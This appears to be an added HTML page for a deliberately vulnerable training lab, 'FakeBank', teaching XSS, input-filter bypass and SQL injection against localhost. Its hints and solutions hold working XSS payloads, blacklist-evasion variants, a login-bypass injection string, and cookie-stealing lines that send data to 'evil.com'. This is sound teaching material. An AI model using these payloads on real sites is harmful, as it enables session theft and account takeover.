@@ -1,0 +1,254 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Lab 5: XSS & Input Validation - FakeBank</title>
+    <link rel="stylesheet" href="/styles.css">
+    <style>
+        .lab-header{background:linear-gradient(135deg,#ec4899,#be185d);color:#fff;padding:2rem 0;}
+        .exercise{background:#fff;border-radius:10px;padding:2rem;margin:1.5rem 0;box-shadow:0 2px 10px rgba(0,0,0,.08);border-left:4px solid #ec4899;}
+        .exercise h3{color:#be185d;margin-bottom:.5rem;}.exercise .objective{background:#fdf2f8;padding:1rem;border-radius:6px;margin:1rem 0;}
+        .exercise .hint{background:#fffbeb;padding:1rem;border-radius:6px;margin:1rem 0;border-left:3px solid #f59e0b;display:none;}
+        .exercise .solution{background:#f0fdf4;padding:1rem;border-radius:6px;margin:1rem 0;border-left:3px solid #22c55e;display:none;}
+        .toggle-btn{padding:.4rem .8rem;font-size:.85rem;cursor:pointer;border:1px solid #ddd;border-radius:4px;background:#f9fafb;margin-right:.5rem;}
+        code{background:#1f2937;color:#10b981;padding:.2rem .5rem;border-radius:4px;font-size:.85rem;}
+        pre{background:#1f2937;color:#10b981;padding:1rem;border-radius:6px;overflow-x:auto;margin:1rem 0;}
+        .owasp-ref{display:inline-block;background:#fee2e2;color:#dc2626;padding:.2rem .6rem;border-radius:12px;font-size:.75rem;font-weight:600;margin-bottom:.5rem;}
+        .nav-lab{display:flex;justify-content:space-between;margin:2rem 0;}.nav-lab a{padding:.6rem 1.2rem;background:#2563eb;color:#fff;text-decoration:none;border-radius:6px;}
+        .concept-box{background:#fdf2f8;border-left:4px solid #ec4899;padding:1.5rem;border-radius:0 8px 8px 0;margin:1.5rem 0;}
+        .concept-box h3{color:#be185d;margin-bottom:.5rem;}
+        .encoding-table{width:100%;border-collapse:collapse;margin:1rem 0;}
+        .encoding-table th,.encoding-table td{border:1px solid #e5e7eb;padding:.5rem;text-align:left;font-size:.9rem;}
+        .encoding-table th{background:#f3f4f6;}
+    </style>
+</head>
+<body>
+    <header><nav class="navbar"><div class="container"><div class="logo"><h1>🏦 FakeBank Lab</h1></div>
+        <ul class="nav-links"><li><a href="/lab">← Dashboard</a></li><li><a href="/lab/jwt">JWT</a></li><li><a href="/lab/logic">Logic</a></li><li><a href="/lab/xss" class="active">XSS</a></li><li><a href="/lab/api">API</a></li><li><a href="/lab/ssrf">SSRF</a></li></ul>
+    </div></nav></header>
+
+    <section class="lab-header"><div class="container">
+        <span class="owasp-ref">OWASP A03:2021 — Injection</span>
+        <h1>💉 Lab 5: XSS & Input Validation Bypass</h1>
+        <p>Learn to inject scripts, bypass filters using encoding, and understand the difference between Reflected, Stored, and DOM-based XSS.</p>
+    </div></section>
+
+    <main><div class="container">
+
+        <div class="concept-box">
+            <h3>🛡️ Input Validation & Encoding</h3>
+            <p>If a filter blocks <code>&lt;script&gt;</code>, can you bypass it using a different "language" the computer understands?</p>
+            <table class="encoding-table">
+                <tr><th>Technique</th><th>Original</th><th>Encoded</th><th>Description</th></tr>
+                <tr><td>URL Encoding</td><td>&lt;</td><td>%3C</td><td>Replace chars with % + hex code</td></tr>
+                <tr><td>HTML Entities</td><td>&lt;</td><td>&amp;lt;</td><td>Use HTML entity names</td></tr>
+                <tr><td>Double Encoding</td><td>%3C</td><td>%253C</td><td>Encode the % itself (%25 = %)</td></tr>
+                <tr><td>Case Mixing</td><td>&lt;script&gt;</td><td>&lt;ScRiPt&gt;</td><td>Mix upper/lower case</td></tr>
+                <tr><td>Alternative Tags</td><td>&lt;script&gt;</td><td>&lt;img onerror=...&gt;</td><td>Use different HTML elements</td></tr>
+            </table>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 5.1: Reflected XSS via Search</h3>
+            <span class="owasp-ref">WSTG-INPV-01</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Inject JavaScript via the search endpoint that gets reflected in the response.</div>
+            <ol>
+                <li>Visit: <code>http://localhost:3000/api/v1/render-search?q=hello</code></li>
+                <li>Notice "You searched for: hello" is rendered directly in HTML</li>
+                <li>Try: <code>?q=&lt;script&gt;alert('XSS')&lt;/script&gt;</code></li>
+                <li>Try: <code>?q=&lt;img src=x onerror=alert('XSS')&gt;</code></li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol1')">✅ Show Solution</button>
+            <div id="sol1" class="solution">
+                <pre># Reflected XSS — script tag
+curl "http://localhost:3000/api/v1/render-search?q=&lt;script&gt;alert('XSS')&lt;/script&gt;"
+# The HTML response includes the script directly!
+
+# Using img tag (alternative vector)
+curl "http://localhost:3000/api/v1/render-search?q=&lt;img%20src=x%20onerror=alert('XSS')&gt;"
+
+# In a real attack, the URL would be sent to a victim:
+# http://localhost:3000/api/v1/render-search?q=%3Cscript%3Edocument.location='http://evil.com/steal?cookie='+document.cookie%3C/script%3E</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 5.2: Stored XSS via Comments</h3>
+            <span class="owasp-ref">WSTG-INPV-02</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Post a comment containing JavaScript that will execute for every future viewer.</div>
+            <ol>
+                <li>Post a normal comment first: <code>{"name":"Student","comment":"Hello!"}</code></li>
+                <li>Post a malicious comment: <code>{"name":"&lt;script&gt;alert('XSS')&lt;/script&gt;","comment":"test"}</code></li>
+                <li>View all comments: <code>GET /api/v1/comments</code></li>
+                <li>If this were rendered in HTML, the script would execute for every user!</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol2')">✅ Show Solution</button>
+            <div id="sol2" class="solution">
+                <pre># Post malicious comment
+curl -X POST http://localhost:3000/api/v1/comments \
+  -H "Content-Type: application/json" \
+  -d '{"name":"&lt;img src=x onerror=alert(document.cookie)&gt;","comment":"Check this out"}'
+
+# View — stored permanently
+curl http://localhost:3000/api/v1/comments
+# The malicious HTML is stored and returned to all viewers</pre>
+                <p><strong>Impact:</strong> Session hijacking, account takeover, defacement. Stored XSS is typically rated HIGH/CRITICAL.</p>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 5.3: Stored XSS via Profile Bio</h3>
+            <span class="owasp-ref">WSTG-INPV-02</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Update a user's bio field with XSS payload that persists in the database.</div>
+            <ol>
+                <li>Update user 4's bio with JavaScript: <code>PUT /api/v1/users/4/profile</code></li>
+                <li>Use payload: <code>{"bio":"&lt;script&gt;fetch('http://evil.com/steal?cookie='+document.cookie)&lt;/script&gt;"}</code></li>
+                <li>View user 4's profile — the XSS payload is stored</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol3')">✅ Show Solution</button>
+            <div id="sol3" class="solution">
+                <pre>curl -X PUT http://localhost:3000/api/v1/users/4/profile \
+  -H "Content-Type: application/json" \
+  -d '{"bio":"&lt;img src=x onerror=alert(document.cookie)&gt; Normal bio text"}'
+
+# Verify it's stored
+curl http://localhost:3000/api/v1/users/4
+# bio field contains the malicious HTML permanently</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 5.4: Bypass the Input Filter — Blacklist Evasion</h3>
+            <span class="owasp-ref">WSTG-INPV-05</span>
+            <div class="objective"><strong>🎯 Objective:</strong> The validation endpoint blocks <code>&lt;script&gt;</code>, <code>alert(</code>, <code>onerror</code>, <code>onload</code>. Bypass ALL of them.</div>
+            <ol>
+                <li>Test blocked input: <code>{"input":"&lt;script&gt;alert(1)&lt;/script&gt;"}</code> → BLOCKED</li>
+                <li>Try case mixing: <code>{"input":"&lt;ScRiPt&gt;alert(1)&lt;/ScRiPt&gt;"}</code></li>
+                <li>Try alternative events: <code>{"input":"&lt;img src=x OnErRoR=alert(1)&gt;"}</code></li>
+                <li>Try different tags: <code>{"input":"&lt;svg/onmouseover=confirm(1)&gt;"}</code></li>
+                <li>Try URL encoding within the input</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'hint4')">💡 Show Hint</button>
+            <button class="toggle-btn" onclick="toggle(this,'sol4')">✅ Show Solution</button>
+            <div id="hint4" class="hint">
+                <strong>Hint:</strong> The blacklist only checks lowercase versions of exact strings. Case mixing and alternative event handlers bypass it. Also try: <code>&lt;svg onmouseover=...</code>, <code>&lt;body onpageshow=...</code>, <code>&lt;input onfocus=... autofocus&gt;</code>
+            </div>
+            <div id="sol4" class="solution">
+                <pre># Bypass 1: Case mixing (blacklist is case-insensitive but exact match)
+curl -X POST http://localhost:3000/api/v1/validate-input \
+  -H "Content-Type: application/json" \
+  -d '{"input":"&lt;SCRIPT&gt;confirm(1)&lt;/SCRIPT&gt;"}'
+# BLOCKED because lowercase check catches it
+
+# Bypass 2: Alternative event handler not in blacklist
+curl -X POST http://localhost:3000/api/v1/validate-input \
+  -H "Content-Type: application/json" \
+  -d '{"input":"&lt;svg onmouseover=confirm(1)&gt;"}'
+# ACCEPTED! "onmouseover" is not in the blacklist
+
+# Bypass 3: Different function (not alert)
+curl -X POST http://localhost:3000/api/v1/validate-input \
+  -H "Content-Type: application/json" \
+  -d '{"input":"&lt;img src=x oNeRrOr=confirm(1)&gt;"}'
+
+# Bypass 4: Use prompt() instead of alert()
+curl -X POST http://localhost:3000/api/v1/validate-input \
+  -H "Content-Type: application/json" \
+  -d '{"input":"&lt;details open ontoggle=prompt(1)&gt;"}'
+
+# Bypass 5: Template literals
+curl -X POST http://localhost:3000/api/v1/validate-input \
+  -H "Content-Type: application/json" \
+  -d '{"input":"&lt;svg onmouseover=window[\"\\x61lert\"](1)&gt;"}'</pre>
+                <p><strong>Lesson:</strong> Blacklist-based filtering ALWAYS fails. Whitelisting and output encoding are the correct defense.</p>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 5.5: SQL Injection Simulation</h3>
+            <span class="owasp-ref">WSTG-INPV-05</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Use SQL injection on the login form to bypass authentication.</div>
+            <ol>
+                <li>Try username: <code>' OR '1'='1</code> with any password</li>
+                <li>Does the server let you in? As which user?</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol5')">✅ Show Solution</button>
+            <div id="sol5" class="solution">
+                <pre>curl -X POST http://localhost:3000/api/v1/login \
+  -H "Content-Type: application/json" \
+  -d "{\"username\":\"' OR '1'='1\",\"password\":\"anything\"}"
+# Logged in as ADMIN! SQL injection bypassed authentication.</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 5.6: Reflected Data in API Response</h3>
+            <span class="owasp-ref">WSTG-INPV-01</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Observe how the search API echoes your input unsanitized in the <code>html_preview</code> field.</div>
+            <ol>
+                <li>Search: <code>curl "http://localhost:3000/api/v1/search?q=&lt;b&gt;bold&lt;/b&gt;"</code></li>
+                <li>Check the <code>html_preview</code> field — your HTML is embedded directly</li>
+                <li>If this is rendered in a page, it's XSS!</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol6')">✅ Show Solution</button>
+            <div id="sol6" class="solution">
+                <pre>curl "http://localhost:3000/api/v1/search?q=%3Cimg%20src=x%20onerror=alert(1)%3E"
+# Response: "html_preview":"&lt;p&gt;Search results for: &lt;img src=x onerror=alert(1)&gt;&lt;/p&gt;"
+# The HTML is ready to be injected into a page</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 5.7: Encoding Practice — Manual Skill Building</h3>
+            <div class="objective"><strong>🎯 Objective:</strong> Practice converting payloads between different encoding schemes.</div>
+            <p>Convert the string <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> into:</p>
+            <ol>
+                <li><strong>URL Encoding:</strong> Replace each special character with %XX</li>
+                <li><strong>Double URL Encoding:</strong> Encode the % signs themselves</li>
+                <li><strong>HTML Entity Encoding:</strong> Use &amp;lt; &amp;gt; etc.</li>
+                <li><strong>Unicode Encoding:</strong> Use \uXXXX format</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol7')">✅ Show Solution</button>
+            <div id="sol7" class="solution">
+                <pre># URL Encoded:
+%3Cscript%3Ealert(1)%3C%2Fscript%3E
+
+# Double URL Encoded:
+%253Cscript%253Ealert(1)%253C%252Fscript%253E
+
+# HTML Entity:
+&amp;lt;script&amp;gt;alert(1)&amp;lt;/script&amp;gt;
+
+# JavaScript Unicode:
+\u003cscript\u003ealert(1)\u003c/script\u003e
+
+# Hex Encoding:
+&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 5.8: Chain XSS with IDOR for Account Takeover</h3>
+            <span class="owasp-ref">WSTG-INPV-01 + WSTG-ATHZ-02</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Describe how you would chain Stored XSS with IDOR to take over another user's account.</div>
+            <p><strong>Think through this attack chain:</strong></p>
+            <ol>
+                <li>Store XSS in your profile bio that steals cookies/tokens</li>
+                <li>When another user views your profile (IDOR endpoint), the XSS fires</li>
+                <li>The XSS sends their session token to your server</li>
+                <li>You use their token to access their account</li>
+            </ol>
+            <p><em>Write out the full attack chain — payload, delivery, impact. This is what goes in a professional report.</em></p>
+        </div>
+
+        <div class="nav-lab">
+            <a href="/lab/logic">← Lab 4: Logic Flaws</a>
+            <a href="/lab/api">Next: API Security →</a>
+        </div>
+    </div></main>
+
+    <footer><div class="container"><p>&copy; 2026 FakeBank Lab. Educational purposes only.</p></div></footer>
+    <script>function toggle(btn,id){const el=document.getElementById(id);el.style.display=el.style.display==='none'||!el.style.display?'block':'none';}</script>
+</body>
+</html>
